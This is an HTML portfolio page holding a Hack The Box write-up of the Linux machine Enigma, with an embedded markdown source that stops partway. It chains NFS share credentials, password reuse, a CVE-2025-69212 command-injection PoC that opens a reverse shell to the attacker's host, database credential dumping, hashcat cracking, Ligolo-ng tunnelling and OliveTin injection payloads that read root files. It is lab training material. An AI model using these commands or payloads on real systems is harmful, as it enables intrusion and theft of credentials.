@@ -1,0 +1,542 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" /><meta name="viewport" content="width=device-width, initial-scale=1.0" /><meta name="description" content="Hack The Box Enigma retired machine write-up: NFS enumeration, credential reuse, command injection, pivoting, and Linux privilege escalation." /><meta property="og:type" content="article" /><meta property="og:title" content="Enigma — Hack The Box Write-up | Ahmet Tanis" /><meta property="og:description" content="An Easy Linux HTB machine covering NFS enumeration, credential reuse, command injection, pivoting, and privilege escalation." /><meta property="og:image" content="enigma-assets/06-olivetin.png" /><meta name="twitter:card" content="summary_large_image" /><title>Enigma — HTB Write-up | Ahmet Tanis</title><link rel="icon" href="favicon.svg" type="image/svg+xml" /><link rel="preconnect" href="https://fonts.googleapis.com" /><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin /><link href="https://fonts.googleapis.com/css2?family=DM+Mono:wght@400;500&family=Space+Grotesk:wght@400;500;600;700&display=swap" rel="stylesheet" />
+<style>
+:root{--ink:#eaf6ff;--muted:#9bb4c5;--dim:#587386;--blue:#49b7ff;--bright:#83d4ff;--purple:#a876ff;--purplebright:#d4bdff;--night:#05090d;--surface:#091219;--line:rgba(113,194,239,.16);--display:"Space Grotesk",system-ui,sans-serif;--mono:"DM Mono",ui-monospace,monospace}*{box-sizing:border-box}html{scroll-behavior:smooth}body{min-width:320px;margin:0;overflow-x:hidden;color:var(--ink);background:var(--night);font-family:var(--display)}body::before{position:fixed;z-index:-2;inset:0;content:"";background:radial-gradient(circle at 76% -8%,rgba(0,128,220,.2),transparent 31rem),radial-gradient(circle at 7% 14%,rgba(139,83,255,.16),transparent 27rem),linear-gradient(105deg,#05090d,#07131d 52%,#05090d);animation:ambient 20s ease-in-out infinite alternate}body::after{position:fixed;z-index:-1;inset:0;pointer-events:none;content:"";opacity:.15;background-image:linear-gradient(rgba(255,255,255,.018) 1px,transparent 1px),linear-gradient(90deg,rgba(255,255,255,.014) 1px,transparent 1px);background-size:34px 34px;mask-image:linear-gradient(to bottom,black,transparent 80%)}@keyframes ambient{to{filter:saturate(1.13);transform:scale(1.05) translate3d(-.4%,.3%,0)}}a{color:inherit;text-decoration:none}img{display:block;max-width:100%}.shell{width:min(1160px,calc(100% - 3rem));margin:0 auto}.header{position:sticky;z-index:10;top:0;border-bottom:1px solid rgba(113,194,239,.2);background:rgba(5,9,13,.83);backdrop-filter:blur(16px)}.nav{display:flex;align-items:center;justify-content:space-between;min-height:74px}.brand{display:inline-flex;align-items:center;gap:.56rem;font-family:var(--mono);font-size:.78rem;letter-spacing:.08em}.mark{display:grid;width:1.85rem;height:1.85rem;place-items:center;border:1px solid var(--blue);color:var(--blue)}.brand span{color:var(--blue)}.links{display:flex;gap:1.5rem;color:var(--muted);font-family:var(--mono);font-size:.7rem}.links a:hover{color:var(--bright)}.progress{position:fixed;z-index:11;top:73px;right:0;left:0;height:3px;background:rgba(73,183,255,.08)}.progress span{display:block;width:0;height:100%;background:linear-gradient(90deg,var(--blue),var(--purplebright));box-shadow:0 0 12px var(--blue)}.hero{padding:clamp(4.5rem,10vw,8rem) 0 4rem;border-bottom:1px solid var(--line)}.back{display:inline-flex;gap:.6rem;align-items:center;margin-bottom:3rem;color:var(--muted);font-family:var(--mono);font-size:.68rem;letter-spacing:.08em;text-transform:uppercase}.back:hover{color:var(--bright)}.eyebrow{display:flex;align-items:center;gap:.65rem;margin:0 0 1rem;color:var(--blue);font-family:var(--mono);font-size:.73rem;letter-spacing:.14em;text-transform:uppercase}.eyebrow::before{width:1.8rem;height:1px;content:"";background:var(--blue);box-shadow:0 0 10px var(--blue)}h1{max-width:900px;margin:0;font-size:clamp(3.6rem,9vw,7.5rem);line-height:.86;letter-spacing:-.08em}.gradient{color:transparent;background:linear-gradient(90deg,var(--bright),var(--purplebright),var(--bright));background-size:200% auto;-webkit-background-clip:text;background-clip:text;-webkit-text-fill-color:transparent;animation:shimmer 8s linear infinite}@keyframes shimmer{to{background-position:200% center}}.lead{max-width:760px;margin:1.8rem 0 0;color:#c0d1dd;font-size:clamp(1.03rem,2vw,1.22rem);line-height:1.7}.meta{display:flex;flex-wrap:wrap;gap:.6rem;margin-top:2rem}.meta span{padding:.45rem .62rem;border:1px solid var(--line);color:var(--bright);background:rgba(73,183,255,.045);font-family:var(--mono);font-size:.63rem;letter-spacing:.05em}main{padding:clamp(3.5rem,7vw,6rem) 0 7rem}.article{width:min(900px,100%);margin:0 auto}.chain{display:grid;grid-template-columns:repeat(5,1fr);margin:0 0 4rem;border:1px solid var(--line);overflow:hidden}.chain div{min-height:116px;padding:1rem;border-right:1px solid var(--line);background:rgba(5,14,20,.34)}.chain div:last-child{border:0}.chain span{display:block;color:var(--blue);font-family:var(--mono);font-size:.59rem}.chain b{display:block;margin-top:1.3rem;font-size:.88rem;font-weight:500}.article h2{margin:4.5rem 0 1.15rem;font-size:clamp(2rem,4vw,3.1rem);line-height:1;letter-spacing:-.06em}.article h2::before{display:block;margin-bottom:.75rem;color:var(--blue);content:"//";font-family:var(--mono);font-size:.75rem;letter-spacing:.1em}.article p{margin:0 0 1.25rem;color:var(--muted);font-size:1.03rem;line-height:1.82}.article strong{color:#d7e9f5}.article a{color:var(--bright);text-decoration:underline;text-underline-offset:.18em}.article blockquote{margin:1.8rem 0;padding:1.2rem 1.35rem;border-left:2px solid var(--purple);color:#c9dff0;background:linear-gradient(90deg,rgba(104,71,166,.18),rgba(73,183,255,.02));font-size:1.04rem;line-height:1.7}.figure{margin:2.25rem 0 2.8rem;border:1px solid rgba(73,183,255,.3);background:var(--surface);box-shadow:0 0 35px rgba(64,116,220,.12);transition:transform .25s ease,border-color .25s ease}.figure:hover{border-color:rgba(168,118,255,.58);transform:translateY(-3px)}.figure img{width:100%}.figure figcaption{padding:.72rem 1rem;border-top:1px solid var(--line);color:var(--dim);font-family:var(--mono);font-size:.6rem;letter-spacing:.06em;text-transform:uppercase}pre{margin:1.6rem 0 2rem;padding:1.2rem 1.35rem;border:1px solid var(--line);overflow:auto;color:#c4ddeb;background:#03090e;font-family:var(--mono);font-size:.76rem;line-height:1.65}code{font-family:var(--mono)}.note{margin:2rem 0;padding:1.35rem;border:1px solid rgba(168,118,255,.36);background:linear-gradient(135deg,rgba(44,29,91,.46),rgba(10,31,46,.62))}.note span{display:block;margin-bottom:.6rem;color:var(--purplebright);font-family:var(--mono);font-size:.64rem;letter-spacing:.12em;text-transform:uppercase}.note p{margin:0;color:#c4d9e7}.end{margin-top:4.5rem;padding:2rem;border:1px solid rgba(73,183,255,.3);background:linear-gradient(135deg,rgba(15,57,82,.52),rgba(4,9,13,.83))}.button{display:inline-flex;align-items:center;gap:.55rem;margin-top:1rem;padding:.78rem 1rem;border:1px solid var(--blue);color:#061119;background:linear-gradient(100deg,var(--blue),var(--purplebright));font-family:var(--mono);font-size:.68rem;letter-spacing:.08em;text-transform:uppercase}.button:hover{box-shadow:0 7px 25px rgba(128,91,255,.3);transform:translateY(-2px)}footer{padding:1.75rem 0;border-top:1px solid var(--line);color:var(--dim);font-family:var(--mono);font-size:.61rem;letter-spacing:.07em;text-transform:uppercase}@media(max-width:700px){.shell{width:min(100% - 2rem,1160px)}.nav{min-height:64px}.links{gap:.9rem;font-size:.62rem}.progress{top:63px}.chain{grid-template-columns:repeat(2,1fr)}.chain div:nth-child(2n){border-right:0}.chain div{border-bottom:1px solid var(--line)}.chain div:last-child{border-bottom:0}.article p{font-size:.96rem}.article h2{margin-top:3.3rem}pre{font-size:.68rem}}@media(max-width:430px){.links a:nth-child(2){display:none}h1{font-size:clamp(3.15rem,17vw,4.5rem)}}@media(prefers-reduced-motion:reduce){*,*::before,*::after{scroll-behavior:auto!important;animation-duration:.01ms!important;animation-iteration-count:1!important;transition-duration:.01ms!important}}
+.article--loading > *{display:none}.article--loading{min-height:20rem}
+</style>
+</head>
+<body>
+<div class="progress" aria-hidden="true"><span id="progress"></span></div><header class="header"><nav class="nav shell" aria-label="Primary navigation"><a class="brand" href="index.html"><b class="mark">AT</b><span>0xNX</span>/portfolio</a><div class="links"><a href="index.html">Home</a><a href="cpts-writeup.html">CPTS</a><a href="index.html#contact">Contact</a></div></nav></header>
+<section class="hero"><div class="shell"><a class="back" href="index.html#writeups">← Back to writeups</a><p class="eyebrow">Hack The Box machine · retired</p><h1>Enigma<span class="gradient">.</span></h1><p class="lead">An Easy Linux machine covering NFS enumeration, credential reuse, authenticated command injection, pivoting, and local privilege escalation.</p><div class="meta"><span>COMPLETED · 2 DEC 2026</span><span>LINUX</span><span>EASY</span><span>SEASON 11</span><span>RETIRED</span></div></div></section>
+<main><article class="article article--loading"><div class="chain" aria-label="Enigma attack chain"><div><span>01 / RECON</span><b>NFS export</b></div><div><span>02 / ACCESS</span><b>Credential reuse</b></div><div><span>03 / FOOTHOLD</span><b>Command injection</b></div><div><span>04 / MOVE</span><b>Database credentials</b></div><div><span>05 / ROOT</span><b>OliveTin RCE</b></div></div>
+<section><h2>Description</h2><p>Enigma is an Easy-difficulty Linux machine that focuses on web application exploitation, credential enumeration, and privilege escalation. An exposed NFS share contained employee credentials. Password reuse led to an internal OpenSTAManager application, where an authenticated OS command injection vulnerability provided a shell as <code>www-data</code>.</p><p>After recovering and cracking credentials from the application's database, I gained access as <code>haris</code>. Finally, a vulnerable OliveTin service running locally allowed command execution as root.</p></section>
+<section><h2>Initial Access</h2><p>I started with a full Nmap scan. The exposed NFS service stood out as a useful starting point.</p><pre>sudo nmap -sS -v -sV -sC --min-rate 5000 -p- -oN nmap 10.129.152.231</pre><pre>showmount -e 10.129.239.191<br><br>Export list for 10.129.239.191:<br>/srv/nfs/onboarding *</pre><p>The export was accessible to everyone, so I mounted it locally and found <code>New_Employee_Access.pdf</code>.</p><pre>mkdir onboarding &amp;&amp; sudo mount -t nfs 10.129.239.191:/srv/nfs/onboarding ./onboarding -o nolock</pre><figure class="figure"><img src="enigma-assets/01-nfs-credentials.png" alt="Employee access PDF discovered on the NFS share" /><figcaption>Credentials discovered in the exposed NFS onboarding share</figcaption></figure><p>The PDF contained credentials for a mail subdomain. After adding <code>mail001.enigma.htb</code> to <code>/etc/hosts</code>, I reached a Roundcube login page.</p><figure class="figure"><img src="enigma-assets/02-roundcube-login.png" alt="Roundcube webmail login page" /><figcaption>Roundcube webmail login</figcaption></figure><pre>kevin:Enigma2024!</pre><p>The credentials worked. I kept the password in mind because it looked like a likely default credential used elsewhere in the Enigma environment.</p><figure class="figure"><img src="enigma-assets/03-roundcube-welcome.png" alt="Welcome email in Roundcube" /><figcaption>Welcome email discovered after the first login</figcaption></figure><p>A welcome email pointed to another employee, Sarah. Testing the same password for her account worked too.</p><pre>sarah:Enigma2024!</pre><figure class="figure"><img src="enigma-assets/04-sarah-email.png" alt="Email containing support application credentials" /><figcaption>Sarah's inbox revealed a second application and credential pair</figcaption></figure><p>The email revealed <code>support_001.enigma.htb</code> and the credentials <code>admin:Ne3s4rtars78s</code>. After adding the hostname and signing in, I found OpenSTAManager 2.9.8.</p><figure class="figure"><img src="enigma-assets/05-openstamanager.png" alt="OpenSTAManager application interface" /><figcaption>OpenSTAManager 2.9.8</figcaption></figure><p>This version is affected by <a href="https://nvd.nist.gov/vuln/detail/CVE-2025-69212" target="_blank" rel="noreferrer">CVE-2025-69212</a>, an authenticated OS command injection issue in its P7M file processing. A user-controlled filename from an uploaded ZIP archive reaches an <code>exec()</code> call without sufficient sanitisation.</p><blockquote>The vulnerable P7M decoder builds an OpenSSL command using the uploaded file name. Escaping the quoted filename lets an authenticated attacker inject arbitrary commands as the web-server user.</blockquote><p>I used the supplied <a href="https://github.com/BridgerAlderson/CVE-2025-69212-PoC" target="_blank" rel="noreferrer">proof of concept</a> to obtain a reverse shell as <code>www-data</code>.</p><pre>python3 exploit.py -t 'http://support_001.enigma.htb' -u admin -p 'Ne3s4rtars78s' --reverse-shell 10.10.15.165 4444<br>nc -lvnp 4444</pre></section>
+<section><h2>Lateral Movement</h2><p>After upgrading the shell, I searched the OpenSTAManager directory for credentials.</p><pre>python3 -c 'import pty; pty.spawn("/bin/bash")'<br># Ctrl + Z<br>stty raw -echo; fg<br>export SHELL=bash<br>export TERM=xterm-256color<br><br>grep -nI "password" * | cut -c1-100</pre><p>The application configuration contained MySQL credentials for the <code>brollin</code> user. Connecting to MySQL and enumerating <code>zz_users</code> revealed a bcrypt hash for <code>haris</code>.</p><pre>hashcat -m 3200 '$2y$10$WHf1T79sxjsZongUKT2jGeexTkvihBQyCZeoYXmObiNphrsZDr6eC' /usr/share/wordlists/rockyou.txt<br><br>...:bestfriends</pre><p>The recovered password worked locally, giving me access as <code>haris</code>.</p><pre>www-data@enigma:~/html/openstamanager$ su haris<br>Password:<br>haris@enigma:/var/www/html/openstamanager$</pre></section>
+<section><h2>Privilege Escalation</h2><p>As <code>haris</code>, I retrieved the user flag and enumerated the host again. A service listening only on <code>127.0.0.1:1337</code> suggested a locally bound application.</p><pre>netstat -ano<br><br>... 127.0.0.1:1337 ... LISTEN ...</pre><p>I used Ligolo-ng to tunnel access to the local service through <code>240.0.0.5</code>.</p><pre># Local machine<br>sudo ligolo-proxy -selfcert<br>sudo ip route add 240.0.0.5/32 dev ligolo<br><br># Target<br>./agent -connect 10.10.15.165:11601 -ignore-cert</pre><figure class="figure"><img src="enigma-assets/06-olivetin.png" alt="OliveTin application available on the locally bound port" /><figcaption>OliveTin exposed through the Ligolo-ng tunnel</figcaption></figure><p>The service was OliveTin 3000.10.0, affected by CVE-2026-27626. Its shell-mode safety check failed to block injection through password-type arguments. The <strong>Backup Database</strong> action exposed exactly that kind of field.</p><figure class="figure"><img src="enigma-assets/07-backup-database.png" alt="OliveTin Backup Database action with a password input" /><figcaption>The Backup Database action accepted a password-type input</figcaption></figure><p>I tested command execution with the following payload:</p><pre>'; id; echo'</pre><figure class="figure"><img src="enigma-assets/08-command-execution.png" alt="Successful id command injection output in OliveTin" /><figcaption>Command execution confirmed</figcaption></figure><p>With execution confirmed, I used the same injection point to read the root flag.</p><pre>'; cat /root/root.txt; echo '</pre><figure class="figure"><img src="enigma-assets/09-root-flag.png" alt="Root flag output shown in OliveTin" /><figcaption>Root flag retrieved</figcaption></figure></section>
+<section class="end"><h2>Lessons Learned</h2><p>When I had access as <code>www-data</code>, I ran LinPEAS but overlooked the credentials it identified. I was too focused on OliveTin and went down a deeper rabbit hole than necessary.</p><p>The main lesson was to avoid tunnel vision during enumeration. Always review the output of enumeration tools carefully, even when you think you have already identified the most promising attack path.</p><div class="note"><span>Takeaway</span><p>Break. Enumerate. Exploit. Escalate. Pivot. Repeat.</p></div><a class="button" href="index.html#writeups">Back to writeups <span>↗</span></a></section></article></main>
+<footer><div class="shell">© <span id="year"></span> Ahmet Tanis · Built for the next objective.</div></footer><script>const bar=document.querySelector('#progress');const update=()=>{const max=document.documentElement.scrollHeight-window.innerHeight;bar.style.width=`${max?Math.min(window.scrollY/max*100,100):0}%`};document.querySelector('#year').textContent=new Date().getFullYear();addEventListener('scroll',update,{passive:true});addEventListener('resize',update);update();</script>
+<script id="writeup-source" type="text/plain">
+# Enigma - Retired
+
+**Completed:** 2 December 2026  
+**Platform:** Hack The Box  
+**Operating System:** Linux  
+**Difficulty:** Easy  
+**Season:** 11
+
+# Description
+
+Enigma is an Easy-difficulty Linux machine that focuses on web application exploitation, credential enumeration, and privilege escalation. The initial foothold is obtained by discovering an exposed NFS share containing employee credentials. Password reuse leads to access to an internal OpenSTAManager application, where an authenticated OS command injection vulnerability provides a foothold as `www-data`. After recovering and cracking credentials from the application's database, we gain access as the user `haris`. Finally, we exploit a vulnerable OliveTin service running locally to execute commands as root.
+
+# Walkthrough
+
+## Initial Access
+
+We started by running an Nmap scan to identify open ports and services:
+
+```
+sudo nmap -sS -v -sV -sC --min-rate 5000 -p- -oN nmap 10.129.152.231
+
+Nmap scan report for 10.129.152.231
+Host is up (0.015s latency).
+Not shown: 65522 closed tcp ports (reset)
+PORT      STATE SERVICE  VERSION
+22/tcp    open  ssh      OpenSSH 9.6p1 Ubuntu 3ubuntu13.16 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|   256 0c:4b:d2:76:ab:10:06:92:05:dc:f7:55:94:7f:18:df (ECDSA)
+|_  256 2d:6d:4a:4c:ee:2e:11:b6:c8:90:e6:83:e9:df:38:b0 (ED25519)
+80/tcp    open  http     nginx 1.24.0 (Ubuntu)
+|_http-title: Did not follow redirect to http://enigma.htb/
+|_http-server-header: nginx/1.24.0 (Ubuntu)
+| http-methods:
+|_  Supported Methods: GET HEAD POST OPTIONS
+110/tcp   open  pop3     Dovecot pop3d
+|_pop3-capabilities: TOP SASL UIDL STLS RESP-CODES AUTH-RESP-CODE PIPELINING CAPA
+| ssl-cert: Subject: commonName=enigma
+| Subject Alternative Name: DNS:enigma
+| Issuer: commonName=enigma
+| Public Key type: rsa
+| Public Key bits: 2048
+| Signature Algorithm: sha256WithRSAEncryption
+| Not valid before: 2026-02-18T20:33:33
+| Not valid after:  2036-02-16T20:33:33
+| MD5:     8361 ca20 2e4e dff6 6e90 1445 7458 9fc3
+| SHA-1:   9f91 b6ed 85b4 517c 0421 c62e 167d 5631 daa6 5a40
+|_SHA-256: 98a8 1f62 b59c 832a 162e 2394 9e41 1e08 46a0 f7c1 529f afcb ea15 eea5 ef52 bb70
+111/tcp   open  rpcbind  2-4 (RPC #100000)
+| rpcinfo:
+|   program version    port/proto  service
+|   100000  2,3,4        111/tcp   rpcbind
+|   100000  2,3,4        111/udp   rpcbind
+|   100000  3,4          111/tcp6  rpcbind
+|   100000  3,4          111/udp6  rpcbind
+|   100003  3,4         2049/tcp   nfs
+|   100003  3,4         2049/tcp6  nfs
+|   100005  1,2,3      35569/udp   mountd
+|   100005  1,2,3      52351/udp6  mountd
+|   100005  1,2,3      54177/tcp6  mountd
+|   100005  1,2,3      54711/tcp   mountd
+|   100021  1,3,4      33631/tcp   nlockmgr
+|   100021  1,3,4      36424/udp   nlockmgr
+|   100021  1,3,4      37963/tcp6  nlockmgr
+|   100021  1,3,4      48926/udp6  nlockmgr
+|   100024  1          49469/tcp6  status
+|   100024  1          56343/udp6  status
+|   100024  1          56667/tcp   status
+|   100024  1          57363/udp   status
+|   100227  3           2049/tcp   nfs_acl
+|_  100227  3           2049/tcp6  nfs_acl
+143/tcp   open  imap     Dovecot imapd (Ubuntu)
+|_ssl-date: TLS randomness does not represent time
+|_imap-capabilities: ID SASL-IR LITERAL+ IMAP4rev1 more LOGINDISABLEDA0001 IDLE ENABLE have STARTTLS post-login LOGIN-REFERRALS listed capabilities Pre-login OK
+| ssl-cert: Subject: commonName=enigma
+| Subject Alternative Name: DNS:enigma
+| Issuer: commonName=enigma
+| Public Key type: rsa
+| Public Key bits: 2048
+| Signature Algorithm: sha256WithRSAEncryption
+| Not valid before: 2026-02-18T20:33:33
+| Not valid after:  2036-02-16T20:33:33
+| MD5:     8361 ca20 2e4e dff6 6e90 1445 7458 9fc3
+| SHA-1:   9f91 b6ed 85b4 517c 0421 c62e 167d 5631 daa6 5a40
+|_SHA-256: 98a8 1f62 b59c 832a 162e 2394 9e41 1e08 46a0 f7c1 529f afcb ea15 eea5 ef52 bb70
+993/tcp   open  ssl/imap Dovecot imapd (Ubuntu)
+| ssl-cert: Subject: commonName=enigma
+| Subject Alternative Name: DNS:enigma
+| Issuer: commonName=enigma
+| Public Key type: rsa
+| Public Key bits: 2048
+| Signature Algorithm: sha256WithRSAEncryption
+| Not valid before: 2026-02-18T20:33:33
+| Not valid after:  2036-02-16T20:33:33
+| MD5:     8361 ca20 2e4e dff6 6e90 1445 7458 9fc3
+| SHA-1:   9f91 b6ed 85b4 517c 0421 c62e 167d 5631 daa6 5a40
+|_SHA-256: 98a8 1f62 b59c 832a 162e 2394 9e41 1e08 46a0 f7c1 529f afcb ea15 eea5 ef52 bb70
+|_imap-capabilities: ID SASL-IR LITERAL+ IMAP4rev1 Pre-login IDLE ENABLE AUTH=PLAINA0001 more have LOGIN-REFERRALS post-login listed capabilities OK
+|_ssl-date: TLS randomness does not represent time
+995/tcp   open  ssl/pop3 Dovecot pop3d
+|_pop3-capabilities: TOP SASL(PLAIN) UIDL USER RESP-CODES AUTH-RESP-CODE PIPELINING CAPA
+|_ssl-date: TLS randomness does not represent time
+| ssl-cert: Subject: commonName=enigma
+| Subject Alternative Name: DNS:enigma
+| Issuer: commonName=enigma
+| Public Key type: rsa
+| Public Key bits: 2048
+| Signature Algorithm: sha256WithRSAEncryption
+| Not valid before: 2026-02-18T20:33:33
+| Not valid after:  2036-02-16T20:33:33
+| MD5:     8361 ca20 2e4e dff6 6e90 1445 7458 9fc3
+| SHA-1:   9f91 b6ed 85b4 517c 0421 c62e 167d 5631 daa6 5a40
+|_SHA-256: 98a8 1f62 b59c 832a 162e 2394 9e41 1e08 46a0 f7c1 529f afcb ea15 eea5 ef52 bb70
+2049/tcp  open  nfs_acl  3 (RPC #100227)
+33631/tcp open  nlockmgr 1-4 (RPC #100021)
+47145/tcp open  mountd   1-3 (RPC #100005)
+54711/tcp open  mountd   1-3 (RPC #100005)
+56667/tcp open  status   1 (RPC #100024)
+59525/tcp open  mountd   1-3 (RPC #100005)
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+```
+
+We were looking for low-hanging fruit in the scan results. NFS stood out as a good starting point, so we enumerated the available exports:
+
+```
+showmount -e 10.129.239.191
+Export list for 10.129.239.191:
+/srv/nfs/onboarding *
+```
+
+The `/srv/nfs/onboarding` export is accessible to everyone. We created a local directory and mounted the NFS share:
+
+```
+mkdir onboarding && sudo mount -t nfs 10.129.239.191:/srv/nfs/onboarding ./onboarding -o nolock
+```
+
+Inside, we found a PDF named `New_Employee_Access.pdf`. When opened, it revealed the following information:
+
+![](LABS/Labs/htb%20labs/Enigma/Pasted%20image%2020261202115128.png)
+
+The PDF contained credentials for a mail application hosted on a subdomain. We added the hostname to our `/etc/hosts` file:
+
+```
+nano /etc/hosts
+
+10.129.239.191  mail001.enigma.htb
+```
+
+Visiting the subdomain revealed a Roundcube webmail login page:
+
+![](LABS/Labs/htb%20labs/Enigma/Pasted%20image%2020261202115423.png)
+
+The credentials from the PDF worked:
+
+```
+kevin:Enigma2024!
+```
+
+I kept the password in mind because it looked like it could be a default credential used within the Enigma organization. Next, we enumerated the application.
+
+We identified Roundcube Webmail version 1.6.16, which is affected by CVE-2026-54432 (Stored XSS) and CVE-2026-54433 (Zero-click Stored XSS). These vulnerabilities were not particularly useful for our current attack path.
+
+We also found a welcome email from Sarah:
+
+![](LABS/Labs/htb%20labs/Enigma/Pasted%20image%2020261202115711.png)
+
+Since the password appeared to be default credential, we tried logging in as Sarah with the same password:
+
+```
+sarah:Enigma2024!
+```
+
+The credentials worked, and we successfully logged in as Sarah.
+
+Inside Sarah's inbox, we found an email containing further information:
+
+![](LABS/Labs/htb%20labs/Enigma/Pasted%20image%2020261202120502.png)
+
+The email revealed another subdomain, along with the following credentials:
+
+```
+admin:Ne3s4rtars78s
+```
+
+We added this subdomain to our `/etc/hosts` configuration and visited `support_001.enigma.htb`. We then logged in using the credentials we had discovered.
+
+![](LABS/Labs/htb%20labs/Enigma/Pasted%20image%2020261202120817.png)
+
+The application was running OpenSTAManager version 2.9.8, which is vulnerable to [CVE-2025-69212](https://nvd.nist.gov/vuln/detail/cve-2025-69212).
+
+The vulnerability is described as follows:
+
+> In version 2.9.8 and earlier, a critical OS command injection vulnerability exists in the P7M (signed XML) file decoding functionality. An authenticated attacker can upload a ZIP file containing a `.p7m` file with a malicious filename to execute arbitrary system commands on the server.
+
+The vulnerable code is shown below:
+
+```
+public static function decodeP7M($file)
+{
+    $directory = pathinfo($file, PATHINFO_DIRNAME);
+    $content = file_get_contents($file);
+
+    $output_file = $directory.'/'.basename($file, '.p7m');
+
+    try {
+        if (function_exists('exec')) {
+            // VULNERABLE - No input sanitization!
+            exec('openssl smime -verify -noverify -in "'.$file.'" -inform DER -out "'.$output_file.'"', $output, $cmd);
+```
+
+The `$file` parameter is passed directly to `exec()` without proper sanitization. Although the value is enclosed in double quotes, an attacker can escape those quotes. The filename originates from an uploaded ZIP archive, making it user-controlled.
+
+The attack flow is as follows:
+
+1. The attacker creates a ZIP archive containing a file with a malicious filename.
+    
+2. The ZIP archive is uploaded through the `importFE_ZIP` plugin.
+    
+3. The application extracts the archive and iterates through its files.
+    
+4. When a `.p7m` file is encountered, `decodeP7M()` is called.
+    
+5. The malicious filename is injected into the `exec()` command.
+    
+6. The injected command executes with the privileges of the web server user.
+    
+
+We used this [POC](https://github.com/BridgerAlderson/CVE-2025-69212-PoC.git), which automates the exploitation process:
+
+```
+python3 exploit.py -t 'http://support_001.enigma.htb' -u admin -p 'Ne3s4rtars78s' --reverse-shell 10.10.15.165 4444
+
+  _______      ________    ___   ___ ___  _____         __ ___ ___  __ ___
+ / ____\ \    / /  ____|  |__ \ / _ \__ \| ____|       / // _ \__ \/_ |__ \
+| |     \ \  / /| |__ ______ ) | | | | ) | |__ ______ / /| (_) | ) || |  ) |
+| |      | \ \/ / |  __|______/ /| | | |/ /|___ \______| '_ \__, |/ / | | / /
+| |____   \  /  | |____    / /_| |_| / /_ ___) |     | (_) |/ // /_ | |/ /_
+ \_____|   \/   |______|  |____|\___/____|____/       \___//_/|____||_|____|
+
+    OpenSTAManager <= 2.9.8  |  OS Command Injection
+    P7M File Processing — decodeP7M() exec() sink
+
+  CVE-2025-69212 Proof of Concept
+
+  ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  [*] Authenticating as admin...
+  [+] Authenticated successfully.
+  ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+  ══════════════════════════════════════════════════════════════
+  ║ PLUGIN DETECTION
+  ══════════════════════════════════════════════════════════════
+  [*] Scanning for P7M vulnerable plugin...
+  [*] Found 84 module(s).
+  [+] Found 2 candidate(s).
+  ├─ Module ID: 14
+  ├─ Plugin ID: 21
+  └─ Upload endpoint: save → http://support_001.enigma.htb/actions.php
+  ══════════════════════════════════════════════════════════════
+
+
+  ══════════════════════════════════════════════════════════════
+  ║ REVERSE SHELL
+  ══════════════════════════════════════════════════════════════
+  ├─ Method: bash
+  └─ Target: 10.10.15.165:4444
+
+  [!] Start listener: nc -lvnp 4444
+
+  [?] Press Enter when ready...
+```
+
+First, we started a Netcat listener:
+
+```
+nc -lvnp 4444
+listening on [any] 4444 ...
+```
+
+Then, we pressed Enter in the POC to send the payload and establish the reverse shell.
+
+## Lateral Movement
+
+Next, we upgraded our shell to make the terminal more interactive. Be careful when performing this step, as using the wrong key combination or command can leave your terminal in an unusable state:
+
+```
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+Ctrl + Z  # Press this key combination on your keyboard; do not type it.
+
+stty raw -echo; fg
+
+export SHELL=bash
+export TERM=xterm-256color
+```
+
+We then searched for credentials in the current application directory, `/var/www/html/openstamanager`:
+
+```
+grep -nI "password" * | cut -c1-100
+
+<SNIP>
+
+config.inc.php:24:$db_password = 'Fri3nds@9099';
+
+<SNIP>
+```
+
+We found what appeared to be MySQL credentials. To confirm, we inspected the configuration file:
+
+```
+cat config.inc.php
+
+// Impostazioni di base per l'accesso al database
+$db_host = 'localhost';
+$db_username = 'brollin';
+$db_password = 'Fri3nds@9099';
+$db_name = 'openstamanager';
+// $port = '|port|';
+$db_options = [
+    // 'sort_buffer_size' => '2M',
+];
+```
+
+We tested the credentials and successfully connected to the MySQL server:
+
+```
+mysql -u brollin -p
+Enter password:
+Welcome to the MySQL monitor.  Commands end with ; or \g.
+Your MySQL connection id is 684
+Server version: 8.0.46-0ubuntu0.24.04.3 (Ubuntu)
+
+Copyright (c) 2000, 2026, Oracle and/or its affiliates.
+
+Oracle is a registered trademark of Oracle Corporation and/or its
+affiliates. Other names may be trademarks of their respective
+owners.
+
+Type 'help;' or '\h' for help. Type '\c' to clear the current input statement.
+
+mysql>
+```
+
+We selected the `openstamanager` database and enumerated the users:
+
+```
+use openstamanager
+SELECT * FROM zz_users;
+
++----+----------+--------------------------------------------------------------+------------------+--------------+----------+---------+---------------------+---------------------+-------------+---------------+---------+
+| id | username | password                                                     | email            | idanagrafica | idgruppo | enabled | created_at          | updated_at          | reset_token | image_file_id | options |
++----+----------+--------------------------------------------------------------+------------------+--------------+----------+---------+---------------------+---------------------+-------------+---------------+---------+
+|  1 | admin    | $2y$10$rTJVUNyGGKPlhw2cFdf5AeDHVMhnIChddcHx2XxVLMQS2KsuSz4Pu | admin@enigma.htb |            1 |        1 |       1 | 2026-02-18 19:26:52 | 2026-02-18 19:26:52 | NULL        |          NULL |         |
+|  2 | haris    | $2y$10$WHf1T79sxjsZongUKT2jGeexTkvihBQyCZeoYXmObiNphrsZDr6eC | haris@enigma.htb |            1 |        5 |       1 | 2026-02-18 20:58:28 | 2026-05-26 11:07:03 | NULL        |          NULL |         |
++----+----------+--------------------------------------------------------------+------------------+--------------+----------+---------+---------------------+---------------------+-------------+---------------+---------+
+2 rows in set (0.00 sec)
+```
+
+The password hashes were bcrypt hashes. We decided to focus on the `haris` account and see whether we could crack its hash. Using Hashcat with mode `3200`, we successfully recovered the password:
+
+```
+hashcat -m 3200 '$2y$10$WHf1T79sxjsZongUKT2jGeexTkvihBQyCZeoYXmObiNphrsZDr6eC' /usr/share/wordlists/rockyou.txt
+
+$2y$10$WHf1T79sxjsZongUKT2jGeexTkvihBQyCZeoYXmObiNphrsZDr6eC:bestfriends
+```
+
+We then tested the recovered credentials by switching to the `haris` account:
+
+```
+www-data@enigma:~/html/openstamanager$ su haris
+Password:
+haris@enigma:/var/www/html/openstamanager$
+```
+
